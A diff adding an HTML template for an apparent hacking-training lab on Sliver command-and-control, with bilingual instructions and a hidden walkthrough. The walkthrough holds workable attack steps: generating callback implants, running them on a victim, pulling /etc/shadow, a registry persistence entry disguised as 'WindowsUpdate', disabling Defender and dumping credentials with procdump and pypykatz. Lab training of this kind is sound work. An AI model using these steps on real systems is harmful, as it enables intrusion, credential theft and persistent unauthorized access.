@@ -1,0 +1,272 @@
+{% extends "base.html" %}
+{% block title %}C2 – Sliver 命令与控制 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <h2 class="text-sm font-semibold" style="color:var(--hl-primary)">C2 – Sliver (命令与控制)</h2>
+    <div class="lab-description">
+      <div class="lang-content" data-lang="es">
+        <p class="text-sm text-gray-600 dark:text-gray-400 mt-3 mb-3">
+          在此实验中，你将使用 <strong>Sliver</strong> 练习基本的命令与控制技术。<br>
+          1. 使用某个用户通过 SSH 连接到目标机器（例如 <code>admin</code> / <code>password1</code>，或 <code>alice</code>、<code>bob</code>），类似 <a href="/bruteforce">暴力破解</a> 实验。<br>
+          2. <b>在你的 Kali 上安装并启动 Sliver 服务器</b>，参照<a href="https://afsh4ck.gitbook.io/ethical-hacking-cheatsheet/post-explotacion/post-explotacion/command-and-control-c2/sliver" target="_blank" rel="noopener">完整指南</a>。<br>
+          3. 生成一个植入物（payload），将其传输到受害机器上并执行，以获取 C2 会话。
+        </p>
+      </div>
+      <div class="lang-content" data-lang="en" style="display:none">
+        <p class="text-sm text-gray-600 dark:text-gray-400 mt-3 mb-3">
+          In this lab you will practice basic Command & Control techniques with <strong>Sliver</strong>.<br>
+          1. Connect via SSH to the target machine using one of the users (e.g. <code>admin</code> / <code>password1</code>, or <code>alice</code>, <code>bob</code>) similar to the <a href="/bruteforce">Bruteforce</a> lab.<br>
+          2. <b>Install and start a Sliver server on your Kali</b> following the <a href="https://afsh4ck.gitbook.io/ethical-hacking-cheatsheet/post-explotacion/post-explotacion/command-and-control-c2/sliver" target="_blank" rel="noopener">full guide here</a>.<br>
+          3. Generate an implant (payload), transfer and execute it on the victim machine to get a C2 session.
+        </p>
+      </div>
+    </div>
+
+    <div class="mt-4 hl-code text-xs">
+      <div class="text-gray-400"># 通过 SSH 连接到目标（示例）</div>
+      <div>ssh admin@TARGET_IP</div>
+      <div class="mt-2 text-gray-400"># 注意：使用实验的凭据或通过暴力破解发现的凭据</div>
+    </div>
+  </div>
+
+  <div class="hl-card mb-4">
+    <h3 class="text-xs font-semibold uppercase tracking-wider mb-3" style="color:var(--hl-primary)">实验目标</h3>
+    <ul class="text-sm text-gray-600 dark:text-gray-400 ml-4 list-disc">
+      <li>通过 SSH 连接到实验机器。</li>
+      <li>在 Kali 上启动 Sliver C2 并为目标架构生成植入物。</li>
+      <li>将植入物传输到受害机器并执行。</li>
+      <li>与 Sliver 会话交互，进行枚举和基本的权限提升。</li>
+    </ul>
+  </div>
+
+  <div class="hl-card border-l-4" style="border-left-color:var(--hl-primary)">
+    <div class="text-xs uppercase tracking-wider mb-2" style="color:var(--hl-primary)">验证Flag</div>
+    {% if is_progress_user %}
+    <div class="flex gap-2 items-end flex-wrap">
+      <div class="flex-1 min-w-[220px]">
+        <input id="lab-flag-input" type="text" placeholder="HL{...}"
+               value="{{ current_lab_validated_flag | e }}"
+               class="hl-input font-mono text-xs"
+               {% if current_lab_id in completed_lab_ids %}disabled{% endif %}>
+      </div>
+      <button id="lab-complete-btn" onclick="submitLabFlag('{{ current_lab_id }}')"
+              class="lab-complete-btn h-[34px] {% if current_lab_id in completed_lab_ids %}lab-complete-btn--done{% endif %}"
+              title="{% if current_lab_id in completed_lab_ids %}取消标记实验为已完成{% else %}验证实验的flag{% endif %}">
+        <i class="ph {% if current_lab_id in completed_lab_ids %}ph-arrow-counter-clockwise{% else %}ph-flag-checkered{% endif %} text-sm"></i>
+        <span>{% if current_lab_id in completed_lab_ids %}取消标记{% else %}验证flag{% endif %}</span>
+      </button>
+    </div>
+    {% else %}
+    <div class="flex gap-2 items-end flex-wrap">
+      <div class="flex-1 min-w-[220px]">
+        <input id="lab-flag-input" type="text" placeholder="HL{...}"
+               class="hl-input font-mono text-xs"
+               disabled>
+      </div>
+      <button id="lab-complete-btn" type="button"
+              class="lab-complete-btn h-[34px] lab-complete-btn--disabled"
+              title="登录以验证flags"
+              disabled>
+        <i class="ph ph-lock-simple text-sm"></i>
+        <span>提交flag</span>
+      </button>
+    </div>
+    <a href="/account/login?next={{ request.path }}" class="text-xs mt-2 inline-block hover:opacity-80" style="color:var(--hl-primary)">
+      登录以验证并保存进度
+    </a>
+    {% endif %}
+  </div>
+
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>快速摘要 — 使用 Sliver 的步骤</h3>
+    <ol>
+      <li><strong>安装 Sliver</strong> 在 Kali 上 (客户端 + 服务器):
+        <pre><code class="language-bash">curl -sSL https://sliver.sh/install | sudo bash</code></pre>
+      </li>
+      <li><strong>启动 Sliver</strong> (打开交互式命令行):
+        <pre><code class="language-bash">sliver
+# 首次运行时会生成证书并打开提示符</code></pre>
+      </li>
+      <li><strong>生成植入物</strong> (替换为你的攻击机 IP — 本实验中会自动填入你的客户端 IP):
+        <pre><code class="language-bash"># Linux (amd64)
+          sliver > generate --mtls {{ client_ip }}:443 --os linux --arch amd64
+          # Windows (amd64)
+          sliver > generate --mtls {{ client_ip }}:443 --os windows --arch amd64
+          # macOS (arm64)
+          sliver > generate --mtls {{ client_ip }}:443 --os mac --arch arm64</code></pre>
+      </li>
+      <li><strong>启动 mTLS 监听器</strong> 在 Sliver 中:
+        <pre><code class="language-bash">sliver > mtls --lport 443
+sliver > jobs        # 验证作业是否处于活动状态</code></pre>
+      </li>
+      <li><strong>将植入物传输</strong> 到受害机器并执行 (示例):
+        <pre><code class="language-bash"># 从 Kali: scp/powershell/curl 等，取决于平台
+        scp /home/kali/IMPLANT_NAME admin@10.9.13.63:/tmp/
+        # 在受害的 Linux/Mac 上:
+        chmod +x /tmp/IMPLANT_NAME
+        /tmp/IMPLANT_NAME
+        # 在受害的 Windows 上 (PowerShell):
+        .\IMPLANT_NAME.exe</code></pre>
+      </li>
+      <li><strong>检查会话</strong> 从 Sliver 中并使用它:
+        <pre><code class="language-bash">sliver > sessions
+sliver > use <SESSION_ID>
+sliver (SESSION) > help</code></pre>
+      </li>
+      <li><strong>后渗透操作</strong> (示例):
+        <ul>
+          <li>列出进程: <code>ps -aux</code></li>
+          <li>会话信息: <code>info</code> (主机名, 用户, uid, 活动 C2)</li>
+          <li>检查身份和权限: <code>execute -o id</code>, <code>execute -o whoami</code></li>
+          <li>尝试权限提升: <code>execute -o sudo -l</code> (如果适用)</li>
+          <li>下载重要文件: <code>download /etc/shadow /home/kali/shadow</code> (需要权限)</li>
+          <li>运行远程命令: <code>execute -o uname -a</code></li>
+        </ul>
+      </li>
+      <li><strong>基本的持久化</strong> (Windows 示例):
+        <pre><code class="language-bash">sliver (SESSION) > execute -o cmd -Command "reg add HKLM\Software\Microsoft\Windows\CurrentVersion\Run /v WindowsUpdate /t REG_SZ /d \"C:\\Users\\Public\\IMPLANT_NAME.exe\" /f"</code></pre>
+      </li>
+    </ol>
+
+    <h3>实验室提示与 OPSEC</h3>
+    <ul>
+      <li>Sliver 植入物较大 (~15MB)，默认使用 mTLS 加密。</li>
+      <li>如果 Defender 在 Windows 上检测到该二进制文件，仅在受控的实验环境中禁用它。</li>
+      <li>练习进程迁移、内存转储 (<code>procdump</code>)，并在 Kali 上使用 <code>pypykatz</code> 提取以查看凭据。</li>
+    </ul>
+
+    <h3>有用命令 (摘要)</h3>
+    <pre><code class="language-bash"># 安装
+curl -sSL https://sliver.sh/install | sudo bash
+
+# 启动 sliver
+sliver
+
+# 生成植入物
+sliver > generate --mtls {{ client_ip }}:443 --os windows --arch amd64
+
+# 启动 mTLS 监听器
+sliver > mtls --lport 443
+
+# 列出会话
+sliver > sessions
+
+# 使用会话
+sliver > use <ID>
+
+# 后渗透
+      sliver (ID) > ps
+      sliver (ID) > info
+      sliver (ID) > execute -o id
+      sliver (ID) > execute -o uname -a
+      sliver (ID) > execute -o sudo -l
+      sliver (ID) > download /etc/shadow /home/kali/shadow</code></pre>
+
+    <h3>参考资料</h3>
+    <ul>
+      <li><a href="https://github.com/BishopFox/sliver" target="_blank" rel="noopener">GitHub - BishopFox/sliver</a></li>
+      <li>在 <code>sliver</code> 客户端内查阅 <code>help</code> 获取更多命令，以及 <code>armory</code> 获取扩展。</li>
+      <li><a href="https://afsh4ck.gitbook.io/ethical-hacking-cheatsheet/post-explotacion/post-explotacion/command-and-control-c2/sliver" target="_blank" rel="noopener">完整指南 (GitBook) — Sliver C2 (后渗透 / 持久化)</a></li>
+    </ul>
+  </div>
+  
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>Quick summary — Sliver C2 lab steps</h3>
+    <ol>
+      <li><strong>Install Sliver</strong> on Kali (client + server):
+        <pre><code class="language-bash">curl -sSL https://sliver.sh/install | sudo bash</code></pre>
+      </li>
+      <li><strong>Start Sliver</strong> (open the interactive CLI):
+        <pre><code class="language-bash">sliver
+# On first run it will generate certificates and open the prompt</code></pre>
+      </li>
+      <li><strong>Generate an implant</strong> (replace with your attacker's IP — in this lab it is auto-filled with your client IP):
+        <pre><code class="language-bash"># Linux (amd64)
+          sliver > generate --mtls {{ client_ip }}:443 --os linux --arch amd64
+          # Windows (amd64)
+          sliver > generate --mtls {{ client_ip }}:443 --os windows --arch amd64
+          # macOS (arm64)
+          sliver > generate --mtls {{ client_ip }}:443 --os mac --arch arm64</code></pre>
+      </li>
+      <li><strong>Start an mTLS listener</strong> in Sliver:
+        <pre><code class="language-bash">sliver > mtls --lport 443
+sliver > jobs        # check that the job is active</code></pre>
+      </li>
+      <li><strong>Transfer the implant</strong> to the victim and execute it (examples):
+        <pre><code class="language-bash"># From Kali: scp/powershell/curl depending on platform
+        scp /home/kali/IMPLANT_NAME admin@10.9.13.63:/tmp/
+        # On victim Linux/Mac:
+        chmod +x /tmp/IMPLANT_NAME
+        /tmp/IMPLANT_NAME
+        # On victim Windows (PowerShell):
+        .\IMPLANT_NAME.exe</code></pre>
+      </li>
+      <li><strong>Check sessions</strong> from Sliver and use it:
+        <pre><code class="language-bash">sliver > sessions
+sliver > use <SESSION_ID>
+sliver (SESSION) > help</code></pre>
+      </li>
+      <li><strong>Post-exploitation actions</strong> (examples):
+        <ul>
+          <li>List processes: <code>ps -aux</code></li>
+          <li>Session info: <code>info</code> (hostname, user, uid, active C2)</li>
+          <li>Check identity and privileges: <code>execute -o id</code>, <code>execute -o whoami</code></li>
+          <li>Try privilege escalation: <code>execute -o sudo -l</code> (if applicable)</li>
+          <li>Download important files: <code>download /etc/shadow /home/kali/shadow</code> (requires privileges)</li>
+          <li>Run remote commands: <code>execute -o uname -a</code></li>
+        </ul>
+      </li>
+      <li><strong>Basic persistence</strong> (Windows example):
+        <pre><code class="language-bash">sliver (SESSION) > execute -o cmd -Command "reg add HKLM\Software\Microsoft\Windows\CurrentVersion\Run /v WindowsUpdate /t REG_SZ /d \"C:\\Users\\Public\\IMPLANT_NAME.exe\" /f"</code></pre>
+      </li>
+    </ol>
+    <h3>Tips & OPSEC for the lab</h3>
+    <ul>
+      <li>Sliver implants are large (~15MB) and use mTLS encryption by default.</li>
+      <li>If Defender detects the binary on Windows, disable it only in a controlled lab environment.</li>
+      <li>Practice process migration, memory dumps (<code>procdump</code>), and extraction with <code>pypykatz</code> on your Kali to view credentials.</li>
+    </ul>
+    <h3>Useful commands (summary)</h3>
+    <pre><code class="language-bash"># Install
+curl -sSL https://sliver.sh/install | sudo bash
+
+# Start sliver
+sliver
+
+# Generate implant
+sliver > generate --mtls {{ client_ip }}:443 --os windows --arch amd64
+
+# Start mTLS listener
+sliver > mtls --lport 443
+
+# List sessions
+sliver > sessions
+
+# Use a session
+sliver > use <ID>
+
+# Post-exploitation
+      sliver (ID) > ps
+      sliver (ID) > info
+      sliver (ID) > execute -o id
+      sliver (ID) > execute -o uname -a
+      sliver (ID) > execute -o sudo -l
+      sliver (ID) > download /etc/shadow /home/kali/shadow</code></pre>
+
+    <h3>References</h3>
+    <ul>
+      <li><a href="https://github.com/BishopFox/sliver" target="_blank" rel="noopener">GitHub - BishopFox/sliver</a></li>
+      <li>See <code>help</code> inside the <code>sliver</code> client for more commands and <code>armory</code> for extensions.</li>
+      <li><a href="https://afsh4ck.gitbook.io/ethical-hacking-cheatsheet/post-explotacion/post-explotacion/command-and-control-c2/sliver" target="_blank" rel="noopener">Full guide (GitBook) — Sliver C2 (Post-exploitation / Persistence)</a></li>
+    </ul>
+  </div>
+  </div>
+</div>
+
+{% endblock %}
